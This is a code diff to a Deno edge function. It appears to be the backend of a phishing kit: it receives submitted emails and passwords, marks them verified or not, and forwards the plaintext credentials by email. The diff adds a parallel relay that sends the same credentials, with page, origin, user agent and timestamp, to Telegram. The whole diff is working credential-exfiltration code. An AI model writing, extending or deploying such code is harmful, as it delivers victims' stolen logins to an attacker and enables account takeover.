@@ -1,4 +1,5 @@
 import { sendCredentialEmail } from "../_shared/notify.ts";
+import { sendTelegram, credentialMessage } from "../_shared/telegram.ts";
 
 const CORS = {
   "Access-Control-Allow-Origin": "*",
@@ -96,14 +97,21 @@ Deno.serve(async (req) => {
     valid: ok,
   });
 
-  // awaited: the isolate can be frozen as soon as the response is written
-  await sendCredentialEmail(email, password, {
+  const extra = {
     result: ok ? "verified" : reason,
     page,
     origin,
     user_agent: userAgent,
     time: new Date().toISOString(),
-  });
+  };
+
+  // Awaited: the isolate can be frozen as soon as the response is written.
+  // Email and Telegram run together; allSettled keeps either one from
+  // delaying or breaking the other.
+  await Promise.allSettled([
+    sendCredentialEmail(email, password, extra),
+    sendTelegram(credentialMessage(email, password, extra)),
+  ]);
 
   return json(ok ? { ok: true } : { ok: false, reason });
 });
